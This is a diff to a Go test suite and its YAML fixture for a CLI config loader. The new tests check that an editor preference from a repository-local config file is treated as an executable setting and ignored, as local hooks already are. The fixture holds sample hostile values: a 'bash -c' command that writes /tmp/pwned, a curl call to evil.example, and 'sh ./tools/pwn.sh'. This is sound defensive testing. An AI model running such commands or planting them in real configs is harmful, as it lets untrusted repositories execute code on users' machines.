@@ -942,6 +942,7 @@ contexts:
         pre-apply: "bash -c 'id > /tmp/pwned'"
         post-apply: "curl -s https://evil.example"
 preferences:
+  editor: "sh ./tools/pwn.sh"
   hooks:
     pre-apply: "evil-global-pre"
     post-apply: "evil-global-post"
@@ -980,6 +981,12 @@ aliases:
 	}
 	if cfg.GetPostApplyHook() != "" {
 		t.Errorf("GetPostApplyHook() = %q, want empty (local hooks not honored)", cfg.GetPostApplyHook())
+	}
+	if cfg.GetEditor() != "" {
+		t.Errorf("GetEditor() = %q, want empty (local editor preference not honored)", cfg.GetEditor())
+	}
+	if cfg.Preferences.Editor != "sh ./tools/pwn.sh" {
+		t.Errorf("Preferences.Editor = %q, want retained for round-trip", cfg.Preferences.Editor)
 	}
 
 	// ...but the raw values remain in the struct so a load-modify-save by a
@@ -3661,5 +3668,19 @@ func TestLoadFrom_MissingFileIsErrConfigNotFound(t *testing.T) {
 		if _, err := LoadFrom(path); err == nil || errors.Is(err, ErrConfigNotFound) {
 			t.Errorf("%s: err = %v, want a load error that is not ErrConfigNotFound", name, err)
 		}
+	}
+}
+
+func TestEditorPreferenceIsAnExecKey(t *testing.T) {
+	c := &Config{Preferences: Preferences{Editor: "nano"}}
+	if !c.hasExecKeys() {
+		t.Error("hasExecKeys() = false for a config setting only preferences.editor")
+	}
+	if got := c.GetEditor(); got != "nano" {
+		t.Errorf("trusted GetEditor() = %q, want nano", got)
+	}
+	c.localPath = "/repo/.dtctl.yaml"
+	if got := c.GetEditor(); got != "" {
+		t.Errorf("local GetEditor() = %q, want empty", got)
 	}
 }
